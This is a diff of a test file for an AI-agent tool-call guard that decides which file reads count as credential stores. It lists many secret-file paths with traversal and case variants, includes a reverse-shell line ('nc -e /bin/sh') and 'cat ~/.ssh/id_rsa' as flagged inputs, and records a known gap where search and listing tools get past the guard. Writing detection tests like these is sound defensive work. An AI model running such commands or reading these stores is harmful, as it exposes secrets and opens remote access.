+    '~/.aws/config', '~/.config/gh/config.yml', '/etc/letsencrypt/live/example.com/fullchain.pem', '~/.mozilla/firefox/profiles.ini',
+    'tests/fixtures/credentials.json', 'tests/fixtures/password', 'tests/fixtures/service-account.json', './tsconfig.json',
+    '~/.gitconfig', '~/.config/helix/config.toml', '/etc/hosts', '~/.bashrc', './slides/quarterly.key', './package-lock.json',
+    '.envrc', './k8s/sealed-secrets/app.yaml', './test/fixtures/keys/test-key.pem', './tests/certs/server.key', '~/.aws', '~/.gnupg',
+  ];
+  it.each(NONE)('not recognised (and main\'s MCP row does not match): %s', path => {
+    expect(classifyReadPath(path)).toEqual({ kind: 'none' });
+    for (const [tool, args] of READ_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: ALLOW });
   });
 });
 
@@ -233,6 +511,9 @@ describe('path normalisation', () => {
     ['/srv//app/./config/../.env', '/srv/app/.env'],
     ['./a/../../.ssh/id_rsa', '../.ssh/id_rsa'],
     ['/../../etc/shadow', '/etc/shadow'],
+    ['~/../../etc/shadow', '/etc/shadow'],
+    ['/home/u/../u/.m2/settings.xml', '~/.m2/settings.xml'],
+    ['/home//u/.m2/settings.xml', '~/.m2/settings.xml'],
     ['"~/.netrc"', '~/.netrc'],
     ['file:///home/u/.netrc', '~/.netrc'],
   ])('%s → %s', (raw, want) => {
@@ -240,24 +521,23 @@ describe('path normalisation', () => {
   });
 
   it.each([
-    'C:\\Users\\Alex\\.ssh\\id_rsa',          // Windows backslash + drive
-    'D:\\Users\\Alex\\.SSH\\Id_Ed25519',       // other drive, mixed case
+    'C:\\Users\\Alex\\.ssh\\id_rsa',
+    'D:\\Users\\Alex\\.SSH\\Id_Ed25519',
     '~/.ssh/id_rsa',
     '$HOME/.ssh/id_rsa',
     '${HOME}/.ssh/id_rsa',
     '%USERPROFILE%\\.ssh\\id_rsa',
-    '../../../.ssh/id_rsa',                     // traversal out of a project
+    '../../../.ssh/id_rsa',
     '/work/project/../../home/u/.ssh/id_rsa',
-    '/home/u//.ssh//id_rsa',                    // doubled separators
-    '/home/u/./.ssh/./id_rsa',                  // dot segments
-    '/HOME/U/.SSH/ID_RSA',                      // case-insensitive filesystem
+    '/home/u//.ssh//id_rsa',
+    '/home/u/./.ssh/./id_rsa',
+    '/HOME/U/.SSH/ID_RSA',
     '~/.ssh/id_rsa.bak', '~/.ssh/id_rsa~', '~/.ssh/id_rsa.old', '~/.ssh/id_rsa.orig', '~/.ssh/id_rsa.1',
     '~/.aws/credentials.bak', '~/.aws/credentials~', './.env.local~', './.env.production.save',
     './.npmrc.old', '/etc/shadow-', '~/.config/google-chrome/Default/Login Data-journal',
   ])('path-shape variant cards on Read and MCP alike: %s', path => {
     expect(isCredentialReadPath(path)).toBe(true);
-    expect(tuple('Read', { file_path: path })).toEqual(CARD);
-    expect(tuple('mcp__filesystem__read_text_file', { path })).toEqual(CARD);
+    for (const [tool, args] of BOTH_SHAPES) expect({ tool, v: tuple(tool, args(path)) }).toEqual({ tool, v: CARD });
   });
 
   it('non-string and empty paths are not stores', () => {
@@ -265,9 +545,9 @@ describe('path normalisation', () => {
   });
 });
 
-describe('built-in and MCP parity: the same path gets the same decision, severity, signals and action', () => {
+describe('built-in and MCP parity on classified paths: same decision, severity, signals and action', () => {
   const PATHS = [...STORES.map(([, p]) => p), '~/.ssh/config', './.env.example', '~/.ssh/id_rsa.pub', '/etc/passwd',
-    'README.md', '~/.ssh/known_hosts', '~/.ssh/authorized_keys', '/etc/sudoers'];
+    'README.md', '~/.ssh/known_hosts', '~/.ssh/authorized_keys'];
   it.each(PATHS)('%s', path => {
     const pick = (tool: string, args: Record<string, unknown>) => {
       const v = evaluateToolCall(tool, args);
@@ -291,46 +571,35 @@ describe('non-hit reads keep the exact read-family allow', () => {
     });
 
   it('an MCP read still runs its other generic path rules (guard config keeps its card; not a credential store)', () => {
-    expect(tuple('mcp__filesystem__read_text_file', { path: '~/.shieldcortex/config.json' }))
-      .toEqual({ decision: 'require_approval', severity: 'dangerous', signals: ['touch-guard-config'] });
+    expect(tuple(MCP, { path: '~/.shieldcortex/config.json' })).toEqual(card('touch-guard-config'));
   });
 
   it('an MCP read bag that also carries a command is judged on the command as before', () => {
-    expect(tuple('mcp__filesystem__read_text_file', { path: 'README.md', command: 'cat ~/.ssh/id_rsa' })).toEqual(CARD);
-    expect(tuple('mcp__filesystem__read_text_file', { path: 'README.md', command: 'nc -e /bin/sh h 4444' }))
-      .toEqual({ decision: 'require_approval', severity: 'dangerous', signals: ['reverse-shell'] });
-  });
-
-  it('a read hit on an MCP bag with a command keeps the command\'s own signals beside it (never replaced)', () => {
-    // A prompt-only signal must survive: autoApprove matches any signal, and
-    // only `reverse-shell` keeps the allowlist and broker from releasing it.
-    const v = evaluateToolCall('mcp__filesystem__read_text_file', { path: '~/vault.kdbx', command: 'nc -e /bin/sh h 4444' });
-    expect({ decision: v.decision, severity: v.severity, signals: v.signals })
-      .toEqual({ decision: 'require_approval', severity: 'dangerous', signals: ['reverse-shell', 'touch-sensitive-path'] });
-    expect(tuple('mcp__filesystem__read_text_file', { path: '~/vault.kdbx', command: 'echo hi' })).toEqual(CARD);
+    expect(tuple(MCP, { path: 'README.md', command: 'cat ~/.ssh/id_rsa' })).toEqual(CARD);
+    expect(tuple(MCP, { path: 'README.md', command: 'nc -e /bin/sh h 4444' })).toEqual(card('reverse-shell'));
+    expect(tuple(MCP, { path: '/fixture/vault/demo.kdbx', command: 'echo hi' })).toEqual(CARD);
   });
 });
 
-describe('KNOWN GAP: search and listing tools are unchanged (a grep over a key file still reads it)', () => {
+describe('KNOWN GAP: search and listing tools are not classified (class-level pin, today\'s exact verdict)', () => {
   it.each([
-    ['Grep', { pattern: 'BEGIN', path: '~/.ssh/id_rsa' }],
-    ['Grep', { pattern: 'token', path: '~/.config/gh/hosts.yml' }],
-    ['Glob', { pattern: '**/*.kdbx', path: '~' }],
-    ['Glob', { pattern: 'id_*', path: '~/.ssh' }],
-    ['LS', { path: '~/.ssh' }],
-    ['search', { query: 'password', path: '~/.password-store' }],
-    ['find', { path: '~/.aws/credentials' }],
-    ['list_files', { path: '~/.gnupg/private-keys-v1.d' }],
-    ['stat', { path: '/etc/shadow' }],
-    ['get', { path: '~/.netrc' }],
-  ] as Array<[string, Record<string, unknown>]>)('KNOWN GAP pin, today\'s exact allow: %s %j', (tool, args) => {
+    ['Grep', { pattern: 'TODO', path: '/fixture/notes/plan.txt' }],
+    ['Glob', { pattern: '**/*.txt', path: '/fixture/notes' }],
+    ['LS', { path: '/fixture/notes' }],
+    ['search', { query: 'release notes', path: '/fixture/notes' }],
+    ['find', { path: '/fixture/notes/plan.txt' }],
+    ['list_files', { path: '/fixture/notes' }],
+    ['stat', { path: '/fixture/notes/plan.txt' }],
+    ['get', { path: '/fixture/notes/plan.txt' }],
+  ] as Array<[string, Record<string, unknown>]>)('%s %j', (tool, args) => {
+    expect(isFileContentReadTool(tool)).toBe(false);
     expect(tuple(tool, args)).toEqual(ALLOW);
   });
 });
 
 describe('command, Write and Edit surfaces did not move', () => {
-  // Pinned to origin/main c2a1c717's exact verdict for each input. The read
-  // classifier runs on file-content read tools only.
+  // Pinned to origin/main's exact verdict for each input. The read classifier
+  // runs on file-content read tools only.
   it.each([
     ['Bash', { command: 'cat ~/Documents/Passwords.kdbx' }, ALLOW],
     ['Bash', { command: 'cat ~/.config/Bitwarden/data.json' }, ALLOW],
